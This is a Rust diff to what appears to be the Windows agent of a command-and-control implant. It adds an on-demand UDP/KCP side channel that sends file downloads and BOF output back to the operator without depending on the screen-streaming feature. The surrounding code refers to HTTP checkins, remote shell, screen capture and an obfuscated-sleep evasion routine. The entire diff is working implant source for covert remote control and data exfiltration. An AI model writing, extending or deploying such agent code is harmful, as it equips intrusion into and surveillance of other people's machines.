@@ -945,8 +945,26 @@ fn run_screen_worker_thread(
 
 #[cfg(windows)]
 impl SpecterAgent {
-    /// 获取当前可用的 KCP 会话句柄（独立推流线程优先，其次内联 UDP）。
-    pub(super) fn screen_kcp_session(&self) -> Option<Arc<Mutex<KcpSession>>> {
+    /// 按需创建独立实时 UDP/KCP 通道（不依赖 2590 屏幕推流）。
+    ///
+    /// 返回 `true` 表示当前有可用的 worker 或内联 UDP/KCP 通道。
+    pub(super) fn ensure_realtime_transport(&mut self) -> bool {
+        if self.screen_worker.as_ref().is_some_and(|worker| worker.is_alive()) {
+            return true;
+        }
+        if self.screen_udp.is_some() {
+            return true;
+        }
+        let Some(udp) = self.try_open_screen_udp(&[]) else {
+            return false;
+        };
+        info!("独立实时 UDP/KCP 通道已按需建立（未开启屏幕推流）");
+        self.screen_udp = Some(udp);
+        true
+    }
+
+    /// 获取当前已存在的 KCP 会话句柄（不按需建链）。
+    pub(super) fn screen_existing_kcp_session(&self) -> Option<Arc<Mutex<KcpSession>>> {
         if let Some(worker) = self.screen_worker.as_ref()
             && let Some(session) = worker.kcp_session()
         {
@@ -955,7 +973,20 @@ impl SpecterAgent {
         self.screen_udp.as_ref().and_then(|udp| udp.kcp_session())
     }
 
-    /// 通过当前可用的屏幕 KCP 通道发送业务包（文件下载等）。
+    /// 获取当前可用的 KCP 会话句柄（独立推流线程优先，其次内联 UDP；必要时按需建链）。
+    pub(super) fn screen_kcp_session(&mut self) -> Option<Arc<Mutex<KcpSession>>> {
+        if let Some(worker) = self.screen_worker.as_ref()
+            && let Some(session) = worker.kcp_session()
+        {
+            return Some(session);
+        }
+        if self.screen_udp.is_none() {
+            let _ = self.ensure_realtime_transport();
+        }
+        self.screen_udp.as_ref().and_then(|udp| udp.kcp_session())
+    }
+
+    /// 通过当前可用的 KCP 通道发送业务包（文件下载、BOF 输出等）。
     pub(super) fn send_screen_kcp_channel(
         &mut self,
         channel: u32,
@@ -964,6 +995,9 @@ impl SpecterAgent {
     ) -> Option<SendOutcome> {
         if let Some(worker) = self.screen_worker.as_ref().filter(|w| w.is_alive()) {
             return Some(worker.send_kcp_channel(channel, request_id, payload));
+        }
+        if self.screen_udp.is_none() && !self.ensure_realtime_transport() {
+            return None;
         }
         self.screen_udp.as_mut().map(|udp| udp.send_kcp_channel(channel, request_id, payload))
     }
@@ -1119,7 +1153,17 @@ impl SpecterAgent {
         let monitor_index = self.screen_monitor_index;
 
         // 优先尝试建立 UDP 并交给独立 OS 线程：不受主循环 HTTP checkin / shell / download 阻塞。
-        if let Some(udp) = self.try_open_screen_udp(payload) {
+        // 若独立实时 KCP 通道已提前存在且端口一致，直接复用，避免重置 KCP 会话。
+        let requested_port =
+            super::screen_udp::parse_screen_endpoint(payload).map_or(0, |(_host, port)| port);
+        let reusable = self
+            .screen_udp
+            .as_ref()
+            .filter(|udp| requested_port == 0 || udp.peer_port() == requested_port)
+            .is_some();
+        let opened_udp =
+            if reusable { self.screen_udp.take() } else { self.try_open_screen_udp(payload) };
+        if let Some(udp) = opened_udp {
             match spawn_screen_worker(request_id, fps, max_height, monitor_index, udp) {
                 Ok(worker) => {
                     self.screen_worker = Some(worker);
@@ -1375,6 +1419,27 @@ impl SpecterAgent {
             return;
         }
         if self.screen_stream.is_none() {
+            if self.screen_udp.is_some() {
+                // 独立实时 UDP/KCP 通道：没有采集循环，也要按 KCP tick 推进重传/ACK。
+                let deadline = Instant::now() + Duration::from_millis(delay_ms);
+                loop {
+                    let now = Instant::now();
+                    if now >= deadline {
+                        break;
+                    }
+                    if let Some(udp) = self.screen_udp.as_mut() {
+                        udp.pump();
+                    }
+                    let remaining = deadline.saturating_duration_since(Instant::now());
+                    let slice = remaining.min(Duration::from_millis(u64::from(
+                        red_cell_common::transport::kcp::KCP_TICK_INTERVAL_MS,
+                    )));
+                    if !slice.is_zero() {
+                        tokio::time::sleep(slice).await;
+                    }
+                }
+                return;
+            }
             crate::sleep_obf::obfuscated_sleep(delay_ms, self.config.sleep_technique).await;
             return;
         }
@@ -1449,6 +1514,11 @@ impl SpecterAgent {
         _request_id: u32,
         _payload: &[u8],
     ) -> bool {
+        false
+    }
+
+    /// 非 Windows 构建没有独立实时通道，按需建链恒失败。
+    pub(super) fn ensure_realtime_transport(&mut self) -> bool {
         false
     }
 
